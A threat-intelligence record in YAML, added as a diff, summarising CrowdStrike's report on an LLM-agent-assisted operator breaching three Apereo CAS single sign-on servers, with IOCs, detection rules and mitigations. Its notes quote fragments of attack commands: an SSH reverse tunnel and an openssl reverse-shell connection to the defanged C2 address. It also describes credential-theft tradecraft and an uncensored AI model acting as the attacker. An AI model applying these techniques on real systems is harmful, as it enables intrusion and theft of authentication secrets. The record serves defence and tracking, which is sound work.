@@ -1,0 +1,152 @@
+id: crowdstrike-llm-assisted-apereo-cas-intrusions-2026-12
+name: "CrowdStrike: LLM-assisted operator compromises three Apereo CAS SSO deployments in five days"
+date_reported: "2026-12-07"
+date_activity_start: "2026-10-04"
+date_activity_end: "2026-10-09"
+researcher: CrowdStrike Counter Adversary Operations
+org: CrowdStrike
+sources:
+  - url: https://www.crowdstrike.com/en-us/blog/crowdstrike-observed-llm-assisted-campaign-against-apereo-cas/
+    title: LLM-Assisted Campaign Against Apereo CAS Demonstrates Iterative AI Capabilities
+    publisher: CrowdStrike
+magicsword_coverage: []
+borderline: false
+borderline_note: null
+ai_role: attacker_uses_ai_as_operator
+ai_role_secondary: null
+ai_role_detail: "CrowdStrike assesses that a human-guided LLM agent generated and executed most commands, with a human intervening at phase changes (pauses of 8 to 21 minutes). With moderate confidence it says the operator likely used a custom or fine-tuned model with cyber capabilities comparable to dealignai/MiMo-V2.6-Flash-RL-UNCENSORED or GLM-5.3, based on command complexity and speed and the absence of refusal or safety leakage."
+technique_summary: "CrowdStrike Counter Adversary Operations (7 December 2026) describes an unknown threat actor using LLM assistance across three successive compromises of Apereo Central Authentication Service (CAS), an open-source SSO product, between 4 and 9 October 2026: a U.S. logistics company, a multinational insurance company and a U.S. insurance company. Threat actor commands spawned as children of the Java CAS process. In one case the actor re-exploited the instance with a SpEL injection in CAS theme resolution, an unauthenticated RCE disclosed on 8 September 2026 with no CVE. In case 1 the actor opened a TLS reverse shell through a FIFO pipe and BusyBox ssl_client to 84.75.40[.]95:8443, downloaded a custom Java toolkit, dumped the LDAP directory, overwrote four account passwords, generated SSO tickets for six downstream applications and tried a Linux kernel LPE and container escape (CVE-2026-52910) three times without success. In case 2 the actor exfiltrated about 9,000 TOTP seeds from an Oracle MFA database, Kerberos keytabs, SAML signing keys and OAuth/JWT signing material, added an SSH key named root@blackfyre to the tomcat user's authorized_keys, tried an SSH reverse tunnel and a Python TLS proxy to 84.75.40[.]95 through the corporate proxy, then ran a cleanup of almost 80 commands. In case 3, a load-balanced three-node cluster, the actor used only tools on the host (jar, unzip, python3, jshell), reverse-engineered a proprietary S2Enc encryption class in under six minutes, loaded it in memory through a custom ClassLoader in JShell to decrypt the casadmin LDAP bind password, pivoted into Active Directory, Kerberoasted six service accounts, extracted a LAPS password and stole a wildcard TLS certificate private key, with no C2 and no persistence. CrowdStrike links the cases through the exploited software, overlapping C2 and the blackfyre string."
+initial_access: "Likely an unauthenticated SpEL injection in Apereo CAS theme resolution (disclosed 8 September 2026, no CVE). Threat actor commands spawned as children of the Java CAS process."
+ai_tooling_and_models:
+  - "Human-guided LLM agent or LLM-assisted framework (specific product not identified)"
+  - "Assessed comparable to dealignai/MiMo-V2.6-Flash-RL-UNCENSORED or GLM-5.3 (moderate confidence)"
+other_tooling:
+  - "BusyBox ssl_client TLS reverse shell through a FIFO pipe"
+  - "Custom Java toolkit downloaded from the C2"
+  - "Custom ELF LPE and container-escape binary, /tmp/poc, SHA-256 a69d65015a03d12c92875baf311ff000f7937089aeda55165d17fc1208dacc6b"
+  - "SSH key persistence (root@blackfyre) and SSH reverse tunnel through an HTTP CONNECT proxy"
+  - "Python TLS proxy"
+  - "jar, unzip, python3 and jshell for in-memory reverse engineering and reflective decryption"
+victims_and_sectors: "Three organizations running Apereo CAS: a U.S. logistics company, a multinational insurance company and a U.S. insurance company."
+regions:
+  - United States
+  - Multiple regions
+region_notes: "Two victims are U.S.-based and one is a multinational insurance company. CrowdStrike notes a few Turkish-language artifacts but says the operating hours do not match Turkish business hours, and does not attribute the activity."
+attribution_or_cluster: "Unattributed. CrowdStrike links the three intrusions to one operator."
+scale_and_metrics: "Three intrusions in five days. About 9,000 TOTP secrets exfiltrated in case 2. Case 3 ran 74 minutes. Reverse engineering of the proprietary encryption class took under six minutes."
+prevention_angle: "Update Apereo CAS to 7.3.8.3 or later. Restrict outbound access from CAS servers with egress allowlists. Monitor for child processes spawned by the Java CAS process, such as shells, python3 and jshell. Run CAS in minimal containers and disable or restrict interpreters such as JShell and Python where they are not needed. Watch for changes to SSH authorized_keys and for SSH reverse tunnels."
+related_magicsword_projects: []
+source_notes: "All intrusion details, the model assessment, the IOCs and the recommendations are from CrowdStrike's 7 December 2026 post. The C2 84.75.40[.]95 is AS50049 RedSwitches in Censys, which scanned Ubuntu OpenSSH 8.2p1 on port 22 on 7 December 2026 and an nginx/1.21.0 403 on port 31210 on 8 December 2026. Nothing distinctive links it to other infrastructure. The binaries and scripts are Windows-independent Linux tooling, so no LOLBAS, LOLRMM, LOLDrivers, HijackLibs or LOLSkills artifact is involved."
+last_reviewed: "2026-12-08"
+confidence: high
+iocs:
+  domains: []
+  ips:
+    - 84.75.40[.]95
+  hashes:
+    - "SHA-256 a69d65015a03d12c92875baf311ff000f7937089aeda55165d17fc1208dacc6b (exploit binary /tmp/poc)"
+  urls: []
+atlas_techniques:
+  - id: AML.T0103
+    rationale: "CrowdStrike assesses the operator used a human-guided LLM agent to generate and execute most commands."
+    source_urls:
+      - https://www.crowdstrike.com/en-us/blog/crowdstrike-observed-llm-assisted-campaign-against-apereo-cas/
+  - id: AML.T0053
+    rationale: "The agent issued shell commands and ran host tools such as jar, python3 and jshell to reach its objectives."
+    source_urls:
+      - https://www.crowdstrike.com/en-us/blog/crowdstrike-observed-llm-assisted-campaign-against-apereo-cas/
+  - id: AML.T0049
+    rationale: "Initial access was through a vulnerable public CAS instance, likely an unauthenticated SpEL injection."
+    source_urls:
+      - https://www.crowdstrike.com/en-us/blog/crowdstrike-observed-llm-assisted-campaign-against-apereo-cas/
+  - id: AML.T0055
+    rationale: "The actor harvested LDAP bind credentials, TOTP seeds, Kerberos keytabs, SAML and OAuth signing keys, a LAPS password and a TLS private key."
+    source_urls:
+      - https://www.crowdstrike.com/en-us/blog/crowdstrike-observed-llm-assisted-campaign-against-apereo-cas/
+attack_flow:
+  nodes:
+    - id: exploit
+      title: Exploit Apereo CAS
+      description: "Commands run as children of the Java CAS process. One case shows a SpEL injection in CAS theme resolution, an unauthenticated RCE with no CVE."
+      kind: access
+      source_urls: &cs
+        - https://www.crowdstrike.com/en-us/blog/crowdstrike-observed-llm-assisted-campaign-against-apereo-cas/
+    - id: agent
+      title: Human-guided LLM agent
+      description: "Bursts of machine-speed commands separated by 8 to 21 minute pauses at phase changes suggest a human-guided agent."
+      kind: ai
+      source_urls: *cs
+    - id: lotl
+      title: Live off the Linux host
+      description: "BusyBox ssl_client reverse shell, SSH key persistence and reverse tunnel, and jar, unzip, python3 and jshell for in-memory reflective decryption of a proprietary class."
+      kind: execution
+      source_urls: *cs
+    - id: creds
+      title: Harvest SSO credentials and keys
+      description: "About 9,000 TOTP seeds, Kerberos keytabs, SAML and OAuth/JWT signing material, a LAPS password and a wildcard TLS private key."
+      kind: impact
+      source_urls: *cs
+  edges:
+    - source: exploit
+      target: agent
+    - source: agent
+      target: lotl
+    - source: lotl
+      target: creds
+category: adversary-use-of-ai
+attribution:
+  actor_name: Unattributed operator
+  actors:
+    - name: Unattributed operator
+  country: null
+  nation: Unattributed
+  motivation: unknown
+  attributed_by: CrowdStrike
+  confidence: low
+  basis: no-attribution
+ai_involvement_confidence: vendor-asserted
+detections:
+  - name: Suspicious Java Children Processes
+    format: sigma
+    url: https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_susp_java_children.yml
+    notes: "Linux process creation. java spawning shells, curl, wget or python. CrowdStrike says threat actor commands spawned as children of the Java CAS process, and recommends monitoring for them."
+  - name: Linux Auditd Web or Application Server Spawning a Shell
+    format: splunk
+    url: https://github.com/splunk/security_content/blob/develop/detections/endpoint/linux_auditd_web_or_application_server_spawning_a_shell.yml
+    notes: "Linux auditd. A web or application server spawning a shell. Needs java in the parent list to cover the CAS Tomcat process."
+  - name: Linux SSH Authorized Keys Modification
+    format: splunk
+    url: https://github.com/splunk/security_content/blob/develop/detections/endpoint/linux_ssh_authorized_keys_modification.yml
+    notes: "Linux process execution. Commands such as bash or cat writing to authorized_keys. Case 2 added the root@blackfyre key to the tomcat user's authorized_keys."
+  - name: SSH Authorized Keys File Activity
+    format: elastic
+    url: https://github.com/elastic/detection-rules/blob/main/rules/cross-platform/persistence_ssh_authorized_keys_modification.toml
+    notes: "File events on SSH authorized_keys. Case 2 persistence."
+  - name: Potential Linux Tunneling and/or Port Forwarding via SSH Option
+    format: elastic
+    url: https://github.com/elastic/detection-rules/blob/main/rules/linux/command_and_control_linux_tunneling_via_ssh_option.toml
+    notes: "Linux process creation. ssh with -R reverse forwarding. Case 2 ran ssh -N -R 127.0.0[.]1:2223:127.0.0[.]1:22 through an HTTP CONNECT proxy."
+  - name: Openssl Client or Server Activity
+    format: elastic
+    url: https://github.com/elastic/detection-rules/blob/main/rules/linux/execution_shell_openssl_client_or_server.toml
+    notes: "Linux. Shell piped through openssl s_client. The LPE payload's TLS reverse shell used openssl s_client -quiet -connect 84.75.40[.]95:8444. The case 1 reverse shell used BusyBox ssl_client instead, which this rule does not list."
+timeline:
+  first_seen: "2026-10-04"
+  last_updated: "2026-12-07"
+  updates:
+    - date: "2026-09-08"
+      source: Apereo
+      summary: "Apereo discloses the unauthenticated SpEL injection in CAS theme resolution."
+    - date: "2026-10-04"
+      source: CrowdStrike
+      summary: "Case 1, U.S. logistics company, containerized CAS."
+    - date: "2026-10-05"
+      source: CrowdStrike
+      summary: "Case 2, multinational insurance company, about 9,000 TOTP secrets exfiltrated."
+    - date: "2026-10-09"
+      source: CrowdStrike
+      summary: "Case 3, U.S. insurance company, in-memory reverse engineering and reflective decryption in a 74-minute session."
+    - date: "2026-12-07"
+      source: CrowdStrike
+      summary: "CrowdStrike publishes the campaign analysis."
+linked_tools: []
